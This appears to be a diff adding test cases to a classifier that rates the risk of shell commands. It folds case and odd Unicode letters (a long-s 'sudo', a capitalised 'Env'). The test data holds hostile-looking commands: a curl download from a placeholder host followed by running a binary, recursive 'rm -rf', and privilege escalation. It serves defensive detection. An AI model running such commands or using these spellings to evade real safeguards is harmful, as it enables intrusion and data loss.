@@ -3735,6 +3735,8 @@ test("a program named in another case is the same program where file names ignor
       }
   assert.equal(riskOf("\u017fudo ls"), "privilege escalation");
   assert.equal(riskOf("echo x | Sh"), "piping text into a shell");
+  // Folding only adds: as written, Env is some program at a path, which may be the download; as env it is a known wrapper of ls.
+  assert.equal(riskOf("curl -o a http://e.example/a; /usr/bin/Env ls"), "piping a download into a shell");
   // Builtins, keywords, options and subcommands keep their case: none of these moves the shell, sets a variable or runs its text.
   assert.equal(riskOf("Cd /tmp/x && rm -rf ."), "recursive or forced rm");
   for (const command of ["Cd /tmp/x && rm -rf y", "Export BASH_ENV=x", "Eval 'sudo ls'", "If true; Then ls; Fi", "Chmod -r a", "Git status", "Git Push -f", "ls -R"]) assert.equal(riskOf(command), undefined, command);
